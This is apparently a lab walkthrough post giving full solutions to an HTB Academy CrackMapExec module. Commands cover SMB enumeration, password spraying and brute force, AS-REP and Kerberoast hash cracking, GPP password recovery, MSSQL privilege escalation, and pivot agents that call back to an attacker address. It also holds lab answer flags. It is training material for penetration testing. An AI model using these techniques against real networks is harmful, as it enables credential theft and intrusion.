@@ -1,0 +1,3191 @@
+# HTB Labs: Part 34 - Using CrackMapExec - Full Solutions
+
+source: https://3bdo-fathi.github.io/posts/htb-academy-part-34-using-crackmapexec/
+
+Series navigation (top of a post). Styles live in assets/css/editorial.css 
+
+Welcome to Part 34 of our hands-on walkthrough series covering the Hack The Box (HTB) Academy Certified Penetration Testing Specialist (CPTS) track. This series breaks down offensive tradecraft from initial enumeration to privilege escalation, network pivoting, and Active Directory exploitation, focused on underlying mechanics and practical remediation.
+
+In this installment, we conduct an exhaustive technical deep-dive into Using CrackMapExec (Tier II • Medium • Offensive). We break down the underlying mechanics of network penetration testing with CrackMapExec (CME/NetExec), SMB enumeration, password spraying, Pass-the-Hash, LSA/SAM dumping, and WMI/WinRM remote execution, dissect hands-on offensive vectors, analyze realistic defensive telemetry, and walk through the lab exercises step-by-step with practical methodology notes.
+
+## Module Specifications & Target Architecture
+
+| Attribute | Specification |
+
+| Module Name | Using CrackMapExec |
+
+| Official HTB Academy Track | https://academy.hackthebox.com/module/98 |
+
+| Curriculum Tier & Difficulty | Tier II • Medium |
+
+| Certification Pathway | HTB Certified Penetration Testing Specialist (CPTS) (Part 34 of 41) |
+
+| Author & Technical Attribution | Abdulrahman M. Fathi (0x3bdo) |
+
+| Content Focus | Hands-on Walkthrough & Remediation |
+
+## Key Technical Takeaways
+
+- Multi-Protocol Auditing: Assesses network services across SMB, WinRM, WMI, RDP, MSSQL, SSH, and LDAP from a single unified CLI.
+
+- Password Spraying at Scale: Executes high-volume credential testing across subnets while avoiding account lockout thresholds.
+
+- Pass-the-Hash Execution: Replays NTLM password hashes across hosts via SMB and WMI to execute commands without plaintext passwords.
+
+- Credential Extraction: Dumps local SAM database hashes, LSA secrets, and Active Directory NTDS.dit hashes directly over the wire.
+
+- Custom Modules & Post-Exploitation: Deploys CME modules (`spider_plus`, `bloodhound`, `mimikatz`) to accelerate lateral movement.
+
+## Executive Summary & Assessment Scope
+
+CrackMapExec (now maintained as NetExec) is the Swiss Army knife for pentesting Windows and Active Directory networks. It automates network enumeration, password spraying, and post-exploitation across multiple enterprise protocols.
+
+This module provides an in-depth operational guide to CrackMapExec. We audit SMB shares, execute password spray campaigns, perform Pass-the-Hash lateral movement, extract domain credentials, and solve every assessment flag.
+
+## Hands-on Lab Walkthrough & Methodology
+
+### Using CrackMapExec
+
+Lab Question (Page 1): What is the name of the option to read the content of the NTDS.dit file?
+
+Flag / Answer: `--ntds`
+
+#### Technical Methodology & Exploit Execution:
+
+no method available
+
+Lab Question: What is the name of the option authenticate locally to a target?
+
+Flag / Answer: `--local-auth`
+
+#### Technical Methodology & Exploit Execution:
+
+From section’s guide:
+
+[img: Figure 1.1 — Lab execution and output verification (Page 1)]
+
+Lab Question (Page 2): What’s the full name of the smb module that starts with zero?
+
+Flag / Answer: `zerologon`
+
+#### Technical Methodology & Exploit Execution:
+
+we use the command
+
+```
+1
+crackmapexec ldap --help -M smb
+```
+
+to list the smb modules:
+
+*
+*
+
+[img: Figure 2.1 — Lab execution and output verification (Page 2)]
+Figure 2.1 — Lab execution and output verification (Page 2)
+
+[img: Figure 2.2 — Lab execution and output verification (Page 2)]
+Figure 2.2 — Lab execution and output verification (Page 2)
+
+### Basic SMB Reconnaissance
+
+Lab Question (Page 3): What’s the name of the target machine?
+
+Flag / Answer: `DC01`
+
+#### Technical Methodology & Exploit Execution:
+
+we run the command:
+
+```
+1
+crackmapexec smb <target-IP>
+```
+
+Lab Question: What’s the domain name of the target machine?
+
+Flag / Answer: `inlanefreight.htb`
+
+#### Technical Methodology & Exploit Execution:
+
+From the same command and screenshot from the previous question:
+
+Lab Question: Is SMB signing False or True?
+
+Flag / Answer: `True`
+
+#### Technical Methodology & Exploit Execution:
+
+From the same command and screenshot from the previous question:
+
+[img: Figure 3.1 — Lab execution and output verification (Page 3)]
+Figure 3.1 — Lab execution and output verification (Page 3)
+
+[img: Figure 3.2 — Lab execution and output verification (Page 3)]
+Figure 3.2 — Lab execution and output verification (Page 3)
+
+[img: Figure 3.3 — Lab execution and output verification (Page 3)]
+Figure 3.3 — Lab execution and output verification (Page 3)
+
+Lab Question (Page 4): What’s the OS version?
+
+Flag / Answer: `Windows 10.0 Build 17763 x64`
+
+#### Technical Methodology & Exploit Execution:
+
+from the same command and screenshot from the previous question:
+
+*we ignore the ‘Server 2019’ part. *
+
+[img: Figure 4.1 — Lab execution and output verification (Page 4)]
+Figure 4.1 — Lab execution and output verification (Page 4)
+
+### Exploiting NULL/Anonymous Sessions
+
+Lab Question (Page 5): What’s the account name that start with car?
+
+Flag / Answer: `carlos`
+
+#### Technical Methodology & Exploit Execution:
+
+we run smb user enumeration the command:
+
+```
+1
+crackmapexec smb <target-IP> -u '' -p '' --users | grep car*
+```
+
+where the grep keeps the lines which has words that begins with ‘car’:
+
+Lab Question: What’s the account name with the description “Service Account for testing”?
+
+Flag / Answer: `engels`
+
+#### Technical Methodology & Exploit Execution:
+
+We will use the same command, but we will grep for the description
+instead:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u '' -p '' --users | grep
+'Service Account for testing'
+```
+
+Lab Question: Including days, hours and minutes, what is the maximum password age?
+
+Flag / Answer: `41 days 23 hours 53 minutes`
+
+#### Technical Methodology & Exploit Execution:
+
+We will look for the smb password policy with the command:
+
+```
+1
+crackmapexec smb <target-IP> -u '' -p '' --pass-pol
+```
+
+[img: Figure 5.1 — Lab execution and output verification (Page 5)]
+Figure 5.1 — Lab execution and output verification (Page 5)
+
+[img: Figure 5.2 — Lab execution and output verification (Page 5)]
+Figure 5.2 — Lab execution and output verification (Page 5)
+
+[img: Figure 5.3 — Lab execution and output verification (Page 5)]
+Figure 5.3 — Lab execution and output verification (Page 5)
+
+Lab Question (Page 6): Which shared folder do we have READ and WRITE privileges?
+
+Flag / Answer: `linux01`
+
+#### Technical Methodology & Exploit Execution:
+
+an attempt to get shares it directly with anonymous login:
+
+```
+1
+crackmapexec smb <target-IP> -u '' -p '' --shares
+```
+
+We get access denied. We need credentials.
+
+Let’s take a look the users list obtained in previous questions (remove the grep
+to obtain the full list):
+
+*
+*
+
+There are passwords mentioned in the user’s description – ‘alina’ and
+‘testaccount’.
+Let’s view the shares with ‘testaccount’ credentials:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u 'testaccount' -p
+'Testing123!' --shares
+```
+
+[img: Figure 6.1 — Lab execution and output verification (Page 6)]
+Figure 6.1 — Lab execution and output verification (Page 6)
+
+[img: Figure 6.2 — Lab execution and output verification (Page 6)]
+Figure 6.2 — Lab execution and output verification (Page 6)
+
+[img: Figure 6.3 — Lab execution and output verification (Page 6)]
+Figure 6.3 — Lab execution and output verification (Page 6)
+
+We have READ and WRITE permissions to the share ‘linux01’
+
+[img: Figure 7.1 — Lab execution and output verification (Page 7)]
+Figure 7.1 — Lab execution and output verification (Page 7)
+
+### Password Spraying
+
+Lab Question (Page 8): What’s the password for the user nicole?
+
+Flag / Answer: `Inlanefreight02!`
+
+#### Technical Methodology & Exploit Execution:
+
+first we will have to prepare the password wordlist, we are told by the
+hint the password is at the format of ‘InlanefreightXX!’ where ‘XX’ is a digit
+(‘01’, ‘02’,.., ‘99’). So let’s create a wordlist of all of the 99 options.
+We will generate the wordlist using the following bash script – to a file called
+‘passwords.txt’:
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+#!/bin/bash
+
+# Create a file named passwords.txt
+output_file="passwords.txt"
+
+# Loop from 01 to 99 and write each password to the file
+for i in $(seq -w 1 99); do
+    echo "Inlanefreight${i}!" >> "$output_file"
+done
+
+# Confirm the file has been created
+echo "Passwords written to $output_file"
+```
+
+I called the script ‘inlane_maker.sh’:
+
+[img: Figure 8.1 — Lab execution and output verification (Page 8)]
+Figure 8.1 — Lab execution and output verification (Page 8)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+crackmapexec smb <target-IP> -u nicole -p passwords.txt
+```
+
+The password is ‘Inlanefreight02!’.
+
+[img: Figure 9.1 — Lab execution and output verification (Page 9)]
+Figure 9.1 — Lab execution and output verification (Page 9)
+
+[img: Figure 9.2 — Lab execution and output verification (Page 9)]
+Figure 9.2 — Lab execution and output verification (Page 9)
+
+[img: Figure 9.3 — Lab execution and output verification (Page 9)]
+Figure 9.3 — Lab execution and output verification (Page 9)
+
+Lab Question (Page 10): Which other account has the STATUS_PASSWORD_MUST_CHANGE flag?
+
+Flag / Answer: `belkis`
+
+#### Technical Methodology & Exploit Execution:
+
+we need to password spray the users, for that we need to get a
+usernames list.
+For that we will use the command:
+
+```
+1
+crackmapexec smb <target-IP> -u '' -p '' --users | tail -n +5 | awk '{print $5}' > userslist.txt
+```
+
+to generate the userslist.txt, here is a peek:
+
+The userslist is ready, let’s password spray with the password we found in the
+previous question – ‘Inlanefreight02!’, we will use the command:
+
+```
+1
+2
+3
+crackmapexec smb <target-IP> -u userslist.txt -p
+Inlanefreight02! --continue-on-success | grep
+"STATUS_PASSWORD_MUST_CHANGE"
+```
+
+[img: Figure 10.1 — Lab execution and output verification (Page 10)]
+Figure 10.1 — Lab execution and output verification (Page 10)
+
+[img: Figure 10.2 — Lab execution and output verification (Page 10)]
+Figure 10.2 — Lab execution and output verification (Page 10)
+
+Lab Question (Page 11): Which user other than peter can also connect via WinRM?
+
+Flag / Answer: `nicole`
+
+#### Technical Methodology & Exploit Execution:
+
+we will conduct full-scale brutefoce on the winrm service.
+Full-scale means in this case that we will take both the ‘userslist.txt’ and the
+‘passwords.txt’ for bruteforce every user for every password, and grep for ‘[+]’
+to display only successes:
+
+```
+1
+2
+crackmapexec winrm <target-IP> -u userslist.txt -p
+passwords.txt --continue-on-success | grep '[+]'
+```
+
+*bruteforce will take 3 to 4 minutes. *
+
+Lab Question: Is there any other local MSSQL account created with the same username and password as the corresponding Active Directory account?
+
+Flag / Answer: `nicole`
+
+#### Technical Methodology & Exploit Execution:
+
+We will bruteforce the mssql server for ‘userslist.txt’ and
+‘passwords.txt’ again 2 times – one for domain level and one for local
+authentication. For that we will use the following commands:
+
+```
+1
+2
+crackmapexec mssql <target-IP> -u userslist.txt -p
+passwords.txt --continue-on-success | grep '[+]'
+```
+
+and
+
+```
+1
+2
+3
+crackmapexec mssql <target-IP> -u userslist.txt -p
+passwords.txt --continue-on-success --local-auth | grep
+'[+]'
+```
+
+There are 2 options, one is ‘grace’ (which was used in the example so we rule
+her out), and ‘nicole’.
+
+[img: Figure 11.1 — Lab execution and output verification (Page 11)]
+Figure 11.1 — Lab execution and output verification (Page 11)
+
+[img: Figure 11.2 — Lab execution and output verification (Page 11)]
+Figure 11.2 — Lab execution and output verification (Page 11)
+
+### Finding ASREPRoastable Accounts
+
+Lab Question (Page 12): Which other account is vulnerable to ASREPRoast?
+
+Flag / Answer: `linda`
+
+#### Technical Methodology & Exploit Execution:
+
+we use the obtained ‘nicole’ credentials to extract the ASREPRoast
+hash, using the command:
+
+```
+1
+2
+crackmapexec ldap <target-IP> -u nicole -p Inlanefreight02!
+-d dc01.inlanefreight.htb --asreproast asreproast.out
+```
+
+There are 3 hashes. We take linda’s.
+
+Lab Question: What’s the password of the account you found?
+
+Flag / Answer: `Password123`
+
+#### Technical Methodology & Exploit Execution:
+
+The command above outputs all the hashes to ‘asreproast.out’
+Let’s crack them using the password list ‘rockyou.txt’.
+We will use the hashcat -m value of 18200 for ‘as-rep’ hash, we will crack the
+hashed using the command:
+
+```
+1
+hashcat -m 18200 asreproast.out rockyou.txt
+```
+
+[img: Figure 12.1 — Lab execution and output verification (Page 12)]
+Figure 12.1 — Lab execution and output verification (Page 12)
+
+*
+*
+
+*we can also copy the content of linda’s hash put it in a separate file and
+proceed from there. *
+
+[img: Figure 13.1 — Lab execution and output verification (Page 13)]
+Figure 13.1 — Lab execution and output verification (Page 13)
+
+[img: Figure 13.2 — Lab execution and output verification (Page 13)]
+Figure 13.2 — Lab execution and output verification (Page 13)
+
+### Searching for Accounts in Group Policy Objects
+
+Lab Question (Page 14): What’s the name of the other account present in the GPO?
+
+Flag / Answer: `diana`
+
+#### Technical Methodology & Exploit Execution:
+
+for this question we are provided with the following credentials
+‘grace: Inlanefreight01!’.
+We will inspect the group policy objects with the following command:
+
+```
+1
+crackmapexec smb <target-IP> -u grace -p Inlanefreight01! -M
+```
+
+gpp_password
+
+*
+*
+
+Lab Question: What’s the password of that account?
+
+Flag / Answer: `HackingGPPlike4Pro`
+
+#### Technical Methodology & Exploit Execution:
+
+In the same screenshot from above we have the password as well.
+
+[img: Figure 14.1 — Lab execution and output verification (Page 14)]
+Figure 14.1 — Lab execution and output verification (Page 14)
+
+[img: Figure 14.2 — Lab execution and output verification (Page 14)]
+Figure 14.2 — Lab execution and output verification (Page 14)
+
+Lab Question (Page 15): Does the account have access to connect to WinRM? (True or False)
+
+Flag / Answer: `True`
+
+#### Technical Methodology & Exploit Execution:
+
+we can determine that with the following command:
+
+```
+1
+2
+crackmapexec winrm <target-IP> -u diana -p
+HackingGPPlike4Pro
+```
+
+The ‘[+]’ means a successful login.
+*we can always confirm with ‘evil-winrm’ login tool as well. *
+
+[img: Figure 15.1 — Lab execution and output verification (Page 15)]
+Figure 15.1 — Lab execution and output verification (Page 15)
+
+### Working with Modules
+
+Lab Question (Page 16): What is the secret word displayed in the default search of user descriptions?
+
+Flag / Answer: `WeLoveHacking`
+
+#### Technical Methodology & Exploit Execution:
+
+We will use grace credentials provided in prior sections to query user-
+descriptions:
+
+```
+1
+2
+crackmapexec ldap <target-IP> -d dc01.inlanefreight.htb -u
+grace -p Inlanefreight01! -M user-desc
+```
+
+Lab Question: Use the module user-desc with the keyword IP . What’s the IP address you found?
+
+Flag / Answer: `172.16.10.9`
+
+#### Technical Methodology & Exploit Execution:
+
+Looking at the obtained screenshots from last question, we are told
+that there are more descriptions were saved to the file ‘/home/htb-ac-
+1099135/.nxc/logs/UserDesc-10.129.124.59-20240930_020905.log’
+Let’s read it, filtering for the keyword ‘IP’:
+
+```
+1
+cat /home/htb-ac-1099135/.nxc/logs/UserDesc-10.129.124.59-20240930_020905.log | grep IP
+```
+
+[img: Figure 16.1 — Lab execution and output verification (Page 16)]
+Figure 16.1 — Lab execution and output verification (Page 16)
+
+[img: Figure 16.2 — Lab execution and output verification (Page 16)]
+Figure 16.2 — Lab execution and output verification (Page 16)
+
+### MSSQL Enumeration and Attacks
+
+Lab Question (Page 17): Test the accounts that we previously identified their credentials. Which other account has permission to do privilege escalation?
+
+Flag / Answer: `engels`
+
+#### Technical Methodology & Exploit Execution:
+
+looking again at the accounts mentioned on the ‘Searching for
+Accounts in Group Policy Objects’ section’s, we check the username ‘engels’:
+
+```
+1
+2
+crackmapexec mssql <target-IP> -u engels -p
+Inlanefreight1998! -M mssql_priv
+```
+
+‘engels’ can attain privilege escalation by impersonate to julio.
+
+Lab Question: What’s the flag located in the database core_app? (Omit b’’ in the response)
+
+Flag / Answer: `Looking@Dat4`
+
+#### Technical Methodology & Exploit Execution:
+
+First let’s try to obtain the flag using robert account without escalating
+our privilege, let’s start with retrieving the databases:
+
+```
+1
+2
+3
+crackmapexec mssql <target-IP> -u engels -p
+Inlanefreight1998! -q "SELECT name FROM
+master.dbo.sysdatabases"
+```
+
+So far all good, we have the databases names, and the ‘core_app’ database is
+included.
+
+[img: Figure 17.1 — Lab execution and output verification (Page 17)]
+Figure 17.1 — Lab execution and output verification (Page 17)
+
+[img: Figure 17.2 — Lab execution and output verification (Page 17)]
+Figure 17.2 — Lab execution and output verification (Page 17)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+2
+crackmapexec mssql <target-IP> -u engels -p
+Inlanefreight1998! -M mssql_priv -o ACTION=privesc
+```
+
+‘engels’ is not sysadmin!
+
+[img: Figure 18.1 — Lab execution and output verification (Page 18)]
+Figure 18.1 — Lab execution and output verification (Page 18)
+
+[img: Figure 18.2 — Lab execution and output verification (Page 18)]
+Figure 18.2 — Lab execution and output verification (Page 18)
+
+[img: Figure 18.3 — Lab execution and output verification (Page 18)]
+Figure 18.3 — Lab execution and output verification (Page 18)
+
+Lab Question (Page 19): What’s the content of the file located at “C:\SQL2019\sql_flag.txt”?
+
+Flag / Answer: `F1l3$_UsinG_MS$QL`
+
+#### Technical Methodology & Exploit Execution:
+
+still having our privileges escalated. Let’s try to execute a simple
+command:
+
+```
+1
+2
+crackmapexec mssql <target-IP> -u engels -p
+Inlanefreight1998! -x whoami
+```
+
+We are in the database ‘svc_mssql’, and we can execute command. Let’s read
+the flag, using the ‘type’ command (as the shell is cmd-based):
+
+[img: Figure 19.1 — Lab execution and output verification (Page 19)]
+Figure 19.1 — Lab execution and output verification (Page 19)
+
+[img: Figure 19.2 — Lab execution and output verification (Page 19)]
+Figure 19.2 — Lab execution and output verification (Page 19)
+
+[img: Figure 19.3 — Lab execution and output verification (Page 19)]
+Figure 19.3 — Lab execution and output verification (Page 19)
+
+```
+1
+2
+crackmapexec mssql <target-IP> -u engels -p
+Inlanefreight1998! -x "type C:\SQL2019\sql_flag.txt"
+```
+
+*we can always finish pillaging with rolling back the privilege escalation with
+the rollback option:
+
+```
+1
+2
+crackmapexec mssql <target-IP> -u engels -p
+Inlanefreight1998! -M mssql_priv -o ACTION=rollback
+```
+
+Now we once again wont be able to obtain neither flag:
+
+*
+
+[img: Figure 20.1 — Lab execution and output verification (Page 20)]
+Figure 20.1 — Lab execution and output verification (Page 20)
+
+[img: Figure 20.2 — Lab execution and output verification (Page 20)]
+Figure 20.2 — Lab execution and output verification (Page 20)
+
+[img: Figure 20.3 — Lab execution and output verification (Page 20)]
+Figure 20.3 — Lab execution and output verification (Page 20)
+
+### Finding Kerberoastable Accounts
+
+Lab Question (Page 21): Which account, excluding grace, peter, and service accounts, is vulnerable to Kerberoasting?
+
+Flag / Answer: `elieser`
+
+#### Technical Methodology & Exploit Execution:
+
+for this section we are provided with the credentials
+‘grace:Inlanefreight01!’
+First, we will have to link the domain to the target IP in ‘/etc/hosts’
+
+```
+1
+sudo nano /etc/hosts
+```
+
+and there we put:
+`<target-IP>` dc01.inlanefreight.htb inlanefreight.htb
+
+Once the domain and IP are linked, we will run the crackmapexec command:
+
+```
+1
+2
+crackmapexec ldap dc01.inlanefreight.htb -u grace -p
+'Inlanefreight01!' --kerberoasting kerberoasting.out
+```
+
+*
+*
+
+‘elieser’ is the only usernames which is not mentioned in the question.
+
+[img: Figure 21.1 — Lab execution and output verification (Page 21)]
+Figure 21.1 — Lab execution and output verification (Page 21)
+
+[img: Figure 21.2 — Lab execution and output verification (Page 21)]
+Figure 21.2 — Lab execution and output verification (Page 21)
+
+[img: Figure 21.3 — Lab execution and output verification (Page 21)]
+Figure 21.3 — Lab execution and output verification (Page 21)
+
+Lab Question (Page 22): What’s the password for that account?
+
+Flag / Answer: `Passw0rd`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s take the hash that was found, and put it in a file ‘hash.txt’ (or go
+for the already existing output file ‘kerberoasting.out’ similarly to what we did
+in ‘Finding ASREPRoastable Accounts’ section. But this time we want only
+‘elieser’ password’
+
+```
+1
+echo '$krb5tgs$23$*elieser$INLANEFREIGHT.HTB$inlanefreight.htb/el ieser*$bae.....58a362' > hash.txt
+```
+
+*
+*
+
+Now that the hash is ready in ‘hash.txt’ – let’s get again the wordlist
+‘rockyou.txt’ to the pwnbox.
+
+When both are ready, we are ready to crack the hash. We will use ‘-m 13100’
+for krbtgt hash:
+
+```
+1
+hashcat -m 13100 hash.txt rockyou.txt
+```
+
+*
+*
+
+[img: Figure 22.1 — Lab execution and output verification (Page 22)]
+Figure 22.1 — Lab execution and output verification (Page 22)
+
+[img: Figure 22.2 — Lab execution and output verification (Page 22)]
+Figure 22.2 — Lab execution and output verification (Page 22)
+
+[img: Figure 22.3 — Lab execution and output verification (Page 22)]
+Figure 22.3 — Lab execution and output verification (Page 22)
+
+Lab Question (Page 23): Which shared folder does this account have READ and WRITE access to?
+
+Flag / Answer: `linux01`
+
+#### Technical Methodology & Exploit Execution:
+
+now that we know the credentials ‘elieser:Passw0rd’ – let’s check to
+what smb shares the user has READ and WRITE access:
+
+```
+1
+crackmapexec smb <target-IP> -u elieser -p Passw0rd --shares
+```
+
+[img: Figure 23.1 — Lab execution and output verification (Page 23)]
+Figure 23.1 — Lab execution and output verification (Page 23)
+
+[img: Figure 23.2 — Lab execution and output verification (Page 23)]
+Figure 23.2 — Lab execution and output verification (Page 23)
+
+### Spidering and Finding Juicy Information in an SMB Share
+
+Lab Question (Page 24): Which other file, not shown in the example, is available in the IT share?
+
+Flag / Answer: `PCNames.txt`
+
+#### Technical Methodology & Exploit Execution:
+
+for this section we are provided with the credentials
+‘grace:Inlanefreight01!’.
+First let’s check the shares we can access with ‘grace’ account:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u grace -p Inlanefreight01! --
+shares
+```
+
+*
+*
+
+Here is the IT share. Let’s take a look in it via the spider feature of
+
+```
+1
+crackmapexec:
+```
+
+```
+1
+2
+crackmapexec smb <target-IP> -u grace -p Inlanefreight01! --
+spider IT --pattern txt
+```
+
+The file shown here but not on the section’s guide example – is ‘PCNames.txt’
+
+[img: Figure 24.1 — Lab execution and output verification (Page 24)]
+Figure 24.1 — Lab execution and output verification (Page 24)
+
+[img: Figure 24.2 — Lab execution and output verification (Page 24)]
+Figure 24.2 — Lab execution and output verification (Page 24)
+
+[img: Figure 24.3 — Lab execution and output verification (Page 24)]
+Figure 24.3 — Lab execution and output verification (Page 24)
+
+Lab Question (Page 25): Use grace credentials to spider in the shared folder Users with the pattern txt. What’s the name of the file you found?
+
+Flag / Answer: `creds.txt`
+
+#### Technical Methodology & Exploit Execution:
+
+in the previous questions we can see also the share ‘Users’.
+So let’s simply change the share to ‘Users’ in the spider-query:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u grace -p Inlanefreight01! --
+spider Users --pattern txt
+```
+
+Lab Question: Use the spider_plus module to search all shares. In which shared folder did you find the file powershelltest.ps1?
+
+Flag / Answer: `Users`
+
+#### Technical Methodology & Exploit Execution:
+
+Let’s use ‘spider_plus’ to run a search on all shares (except some
+default ones):
+
+```
+1
+2
+crackmapexec smb <target-IP> -u grace -p 'Inlanefreight01!'
+-M spider_plus -o EXCLUDE_DIR=IPC$,print$,NETLOGON,SYSVOL
+```
+
+*
+*
+
+[img: Figure 25.1 — Lab execution and output verification (Page 25)]
+Figure 25.1 — Lab execution and output verification (Page 25)
+
+[img: Figure 25.2 — Lab execution and output verification (Page 25)]
+Figure 25.2 — Lab execution and output verification (Page 25)
+
+Lab Question (Page 26): What is the password you found in the powershelltest.ps1 file?
+
+Flag / Answer: `Password1`
+
+#### Technical Methodology & Exploit Execution:
+
+we will use the download flag ‘–get-file’ and then download the
+‘test/powershelltest.ps1’ (the full path we of course know from the previous
+question):
+
+```
+1
+2
+crackmapexec smb <target-IP> -u grace -p Inlanefreight01! --
+share Users --get-file test/powershelltest.ps1
+```
+
+powershelltest.ps1
+
+File was downloaded to our pwnbox as ‘powershelltest.ps1’. let’s read it:
+
+```
+1
+cat powershelltest.ps1
+```
+
+[img: Figure 26.1 — Lab execution and output verification (Page 26)]
+Figure 26.1 — Lab execution and output verification (Page 26)
+
+[img: Figure 26.2 — Lab execution and output verification (Page 26)]
+Figure 26.2 — Lab execution and output verification (Page 26)
+
+[img: Figure 26.3 — Lab execution and output verification (Page 26)]
+Figure 26.3 — Lab execution and output verification (Page 26)
+
+[img: Figure 27.1 — Lab execution and output verification (Page 27)]
+Figure 27.1 — Lab execution and output verification (Page 27)
+
+### Proxychains with CME
+
+Lab Question (Page 28): Read the flag in the shared folder named flag, on server DC01 (172.16.1.10)
+
+Flag / Answer: `U$ing_Pr0xyCh4ins_&_CME`
+
+#### Technical Methodology & Exploit Execution:
+
+in here the machine we start is ‘MS01’, and we need to use to get to
+‘DC01’ which is in an internal network.
+we are also provided with the credentials ‘grace:Inlanefreight01!’.
+We will use 2 methods to solve this question – the first one is via using ‘Ligolo’,
+and the second method is with proxychains+chisel as suggested in the module.
+Method 1: Ligolo.
+We will download Linux proxy (amd64), and Windows agent (amd64) – both
+version 6.2:
+
+```
+1
+2
+wget https://github.com/nicocha30/ligolo-ng/releases/download/v0.6.2/ligolo-
+ng_proxy_0.6.2_linux_amd64.tar.gz -O proxy.gz -q;
+```
+
+```
+1
+2
+wget https://github.com/nicocha30/ligolo-ng/releases/download/v0.6.2/ligolo-
+ng_agent_0.6.2_windows_amd64.zip -O agent.zip -q;
+```
+
+and confirm download
+
+Now that both files are downloaded – first we will set the proxy on the
+pwnbox, then we will use crackmapexec to transfer the agent to ‘MS01’ and
+execute it there to establish pivot to ‘DC01’.
+
+[img: Figure 28.1 — Lab execution and output verification (Page 28)]
+Figure 28.1 — Lab execution and output verification (Page 28)
+
+Let’s ready the proxy:
+
+```
+1
+2
+3
+4
+5
+sudo ip tuntap add user <pwnbox-user> mode tun ligolo;
+sudo ip link set ligolo up;
+sudo ip route add 172.16.1.0/24 dev ligolo;
+tar -xvf proxy.gz;
+./proxy -selfcert;
+```
+
+*
+*
+
+Now that the proxy is listening on the pwnbox, let get the agent to the ‘MS01’.
+First let’s unzip the ‘agent.zip’:
+
+```
+1
+unzip agent.zip
+```
+
+[img: Figure 29.1 — Lab execution and output verification (Page 29)]
+Figure 29.1 — Lab execution and output verification (Page 29)
+
+[img: Figure 29.2 — Lab execution and output verification (Page 29)]
+Figure 29.2 — Lab execution and output verification (Page 29)
+
+[img: Figure 29.3 — Lab execution and output verification (Page 29)]
+Figure 29.3 — Lab execution and output verification (Page 29)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u grace -p Inlanefreight01! --
+put-file ./agent.exe \\Windows\\Temp\\agent.exe
+```
+
+and run:
+
+```
+1
+2
+crackmapexec smb <target-IP> -u grace -p Inlanefreight01! -x
+"C:\Windows\Temp\agent.exe -connect `<attacker-IP>`:11601 -ignore-cert"
+```
+
+The agent is running.
+
+And the proxy:
+
+Received agent joined. Let’s start it:
+session
+1
+start
+
+Tunnel started. We now should have connectivity to ‘DC01’ – whose IP is
+‘172.16.1.10’.
+
+Let’s confirm connectivity to ‘DC01’:
+ping 172.16.1.10 -c 1
+
+[img: Figure 30.1 — Lab execution and output verification (Page 30)]
+Figure 30.1 — Lab execution and output verification (Page 30)
+
+[img: Figure 30.2 — Lab execution and output verification (Page 30)]
+Figure 30.2 — Lab execution and output verification (Page 30)
+
+[img: Figure 30.3 — Lab execution and output verification (Page 30)]
+Figure 30.3 — Lab execution and output verification (Page 30)
+
+We have a connection!
+
+Let’s see what shares we are in:
+
+```
+1
+2
+crackmapexec smb 172.16.1.10 -u grace -p Inlanefreight01! --
+shares
+```
+
+There is a share called ‘flag’.
+
+Let’s see what we have got on that share using the spider technique:
+
+```
+1
+2
+crackmapexec smb 172.16.1.10 -u grace -p Inlanefreight01! --
+spider flag --pattern txt
+```
+
+[img: Figure 31.1 — Lab execution and output verification (Page 31)]
+Figure 31.1 — Lab execution and output verification (Page 31)
+
+[img: Figure 31.2 — Lab execution and output verification (Page 31)]
+Figure 31.2 — Lab execution and output verification (Page 31)
+
+[img: Figure 31.3 — Lab execution and output verification (Page 31)]
+Figure 31.3 — Lab execution and output verification (Page 31)
+
+There is a ‘flag.txt’ in that share. Let’s download it and read it:
+
+```
+1
+2
+crackmapexec smb 172.16.1.10 -u grace -p Inlanefreight01! --
+share flag --get-file flag.txt flag.txt
+```
+
+```
+1
+cat flag.txt
+```
+
+Method 2: proxychains + chisel.
+we reset the established pivot from method 1
+Let’s start by by modifying the ‘/etc/proxychains.conf’, which is already pre-
+installed on the pwnbox:
+
+```
+1
+sudo nano /etc/proxychains.conf
+```
+
+And make sure there is proxying through localhost (127.0.0.1) and port 1080
+(the 1080 is chisel default, it can be changed if necessary).
+We also make sure that we use socks5 (and NOT socks4).
+
+Now that the proxychains.conf is set. Let’s prepare the chisel server and chisel
+client. We will use chisel version 1.7.7.
+
+[img: Figure 32.1 — Lab execution and output verification (Page 32)]
+Figure 32.1 — Lab execution and output verification (Page 32)
+
+[img: Figure 32.2 — Lab execution and output verification (Page 32)]
+Figure 32.2 — Lab execution and output verification (Page 32)
+
+Let’s set the chisel server on our attacking pwnbox:
+
+```
+1
+wget
+```
+
+`https://github.com/jpillora/chisel/releases/download/v1.7.7/`
+chisel_1.7.7_linux_amd64.gz -O chisel.gz -q;
+
+gunzip -d chisel.gz;
+
+```
+1
+chmod +x chisel;
+```
+
+```
+1
+./chisel server --reverse;
+```
+
+The chisel server is up and running and awaiting connections.
+
+Now the chisel client, we will use crackmapexec smb to upload it to the target
+machine:
+
+```
+1
+wget
+```
+
+`https://github.com/jpillora/chisel/releases/download/v1.7.7/`
+chisel_1.7.7_windows_amd64.gz -O chisel.exe.gz -q;
+
+gunzip -d chisel.exe.gz;
+
+```
+1
+2
+crackmapexec smb <target-IP> -u grace -p Inlanefreight01! --
+put-file ./chisel.exe \\Windows\\Temp\\chisel.exe;
+```
+
+and then execute it there:
+
+```
+1
+2
+3
+crackmapexec smb <target-IP> -u grace -p Inlanefreight01! -x
+"C:\Windows\Temp\chisel.exe client `<attacker-IP>`:8080
+R:socks";
+```
+
+[img: Figure 33.1 — Lab execution and output verification (Page 33)]
+Figure 33.1 — Lab execution and output verification (Page 33)
+
+*
+*
+
+And on the server terminal:
+
+We get a sock listen on port 1080
+Now, as we located the flag in the ‘Ligolo’ method – we will skip to the part of
+downloading the flag the reading it:
+
+```
+1
+2
+sudo proxychains crackmapexec smb 172.16.1.10 -u grace -p
+Inlanefreight01! --share flag --get-file flag.txt flag.txt;
+```
+
+```
+1
+cat flag.txt;
+```
+
+*important - use sudo here on proxychains!! *
+
